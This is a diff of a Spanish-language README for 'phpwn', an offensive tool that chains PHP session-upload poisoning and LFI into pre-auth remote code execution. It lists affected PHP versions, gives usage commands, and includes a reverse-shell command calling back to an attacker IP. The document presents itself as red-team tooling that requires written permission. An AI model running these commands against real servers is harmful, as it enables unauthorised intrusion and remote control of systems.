@@ -1,34 +1,44 @@
 <div align="center">
-  <img src="docs/assets/logo.svg" alt="Icono de phpwn" width="96" height="96">
-
-  # phpwn
+  <img src="docs/assets/banner.png" alt="phpwn — sucesor de php2shell: session.upload_progress → LFI → RCE" width="100%">
 
   **Cadena de RCE pre-auth en PHP: `session.upload_progress` → LFI → shell.**
 
   Descubre el sink antes de disparar, envenena el fichero de sesión y entra.
+  *Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
+  first, then a poisoned session file, an `include()` and a shell.*
 
-  Pre-auth RCE chain for CVE-2026-109618 / CVE-2026-109619: sink discovery
-  first, then a poisoned session file, an `include()` and a shell.
+  **[php2shell](https://github.com/notnomoro/php2shell) → phpwn** · *mismo corazón, misma cadena, otra herramienta.*
 
   *Leer antes de disparar. No exagerar. Dejar el objetivo como lo encontraste.*
 
-  ![Python](https://img.shields.io/badge/Python-3.9%2B-3776AB?logo=python&logoColor=white)
-  ![Dependencias](https://img.shields.io/badge/dependencias-ninguna-1f9d55)
-  ![Enfoque](https://img.shields.io/badge/enfoque-red%20team-c0392b)
-  ![Versión](https://img.shields.io/badge/versión-1.0.0-orange)
-  ![Licencia](https://img.shields.io/badge/licencia-MIT-blue)
-  ![Tests](https://img.shields.io/badge/tests-68%20passing-1f9d55)
+  ![Python](https://img.shields.io/badge/Python-3.9%2B-625e58?style=flat-square&logo=python&logoColor=f2efe7)
+  ![Dependencias](https://img.shields.io/badge/dependencias-ninguna-e0b13c?style=flat-square)
+  ![Enfoque](https://img.shields.io/badge/enfoque-red%20team-e84c40?style=flat-square)
+  ![Versión](https://img.shields.io/badge/versión-1.0.0-625e58?style=flat-square)
+  ![Licencia](https://img.shields.io/badge/licencia-MIT-625e58?style=flat-square)
+  ![Tests](https://img.shields.io/badge/tests-68%20passing-e0b13c?style=flat-square)
   ![CI](https://github.com/notnomoro/phpwn/actions/workflows/ci.yml/badge.svg)
-  ![Hecho con ❤](https://img.shields.io/badge/hecho%20con-%E2%9D%A4-c0392b)
+  ![Hecho con ❤](https://img.shields.io/badge/hecho%20con-%E2%9D%A4-e84c40?style=flat-square)
 
   ➡️ [Instalación](docs/instalacion.md) | [Comandos](docs/comandos.md) | [Laboratorio](lab/README.md) | [Reportar un problema](https://github.com/notnomoro/phpwn/issues) ⬅️
 
   <br>
 
-  <img src="docs/screenshots/exploit.gif" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
+  <img src="docs/screenshots/exploit.gif?v=3" alt="phpwn exploit: RCE confirmado con stub plantado" width="780">
 </div>
 
 ---
+
+# ⚡ En 30 segundos
+
+| Pregunta | Respuesta corta |
+|---|---|
+| **¿Qué es?** | El toolkit de la cadena `session.upload_progress` → LFI → RCE, hecho para **no disparar a ciegas** |
+| **¿Qué hace?** | Envenena un fichero de sesión PHP y lo ejecuta vía LFI: RCE pre-auth |
+| **¿Contra qué funciona?** | PHP con `include()` alcanzable y `session.upload_progress` activo (Apache `mod_php` o FPM; no `php -S`) |
+| **¿Cómo empiezo?** | `pip install .` y `phpwn diagnose https://objetivo/` |
+| **¿Y si no hay sink?** | Te lo dice (`none`) con pistas, en vez de gastar peticiones |
+| **¿Es legal?** | Solo con permiso escrito: escribe ficheros en el objetivo |
 
 # 🎯 ¿Qué es esto?
 
@@ -40,8 +50,24 @@ sesión se envenena, el stub se planta y cada comando es una sola petición.
 Nada de memoria, nada de subir un `.php` que el CMS sirva como texto: el
 bloque viaja en base64 dentro de la sesión y lo ejecuta el propio servidor.
 
+### Versiones afectadas
+
+El parche llegó por rama; todo lo anterior lleva la cadena:
+
+| Rama de PHP | Afectada si… |
+|---|---|
+| ≤ 8.1 (EOL) | Siempre: no hubo parche |
+| 8.2 | `< 8.2.35` |
+| 8.3 | `< 8.3.36` |
+| 8.4 | `< 8.4.27` |
+| 8.5 | `< 8.5.12` |
+
+Ojo: la versión es solo una pista. Lo que decide es el sink, y eso se
+comprueba con `diagnose`, no con la cabecera de PHP.
+
 # 🙋 Tabla de contenidos
 
+- ⚡ [En 30 segundos](#-en-30-segundos)
 - 🎯 [¿Qué es esto?](#-qué-es-esto)
 - ✨ [Características](#-características)
 - 🛠️ [Instalación](#️-instalación)
@@ -128,12 +154,12 @@ phpwn revshell https://objetivo/ --lhost 10.10.14.5 --lport 4444
 
 <div align="center">
 
-<img src="docs/screenshots/diagnose.gif" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
+<img src="docs/screenshots/diagnose.gif?v=3" alt="diagnose: matriz de parámetros con un sink confirmado" width="720">
 <br><sub><b>diagnose</b> · un parámetro lee ficheros, el resto se ignora</sub>
 
 <br><br>
 
-<img src="docs/screenshots/shell.gif" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
+<img src="docs/screenshots/shell.gif?v=3" alt="shell interactiva: comandos, PHP puro, subir y bajar ficheros" width="720">
 <br><sub><b>shell</b> · cada orden es una sola petición sobre el stub</sub>
 
 </div>
@@ -217,6 +243,18 @@ el aviso de copyright.
 - Si vas a tocar el código, [Contribuir](CONTRIBUTING.md).
 
 ## 🙏 Créditos
+
+<div align="center">
+  <a href="https://github.com/notnomoro/php2shell">
+    <img src="docs/assets/php2shell.svg" alt="php2shell, la primera versión" width="128">
+  </a>
+
+  ### Primero fue [php2shell](https://github.com/notnomoro/php2shell) — phpwn es su continuación
+
+  *Mismo corazón, misma cadena, otra herramienta.*
+</div>
+
+<br>
 
 phpwn es la continuación de [php2shell](https://github.com/notnomoro/php2shell):
 misma cadena, pero reordenada en módulos, con proxy, reverse shell, modo PHP
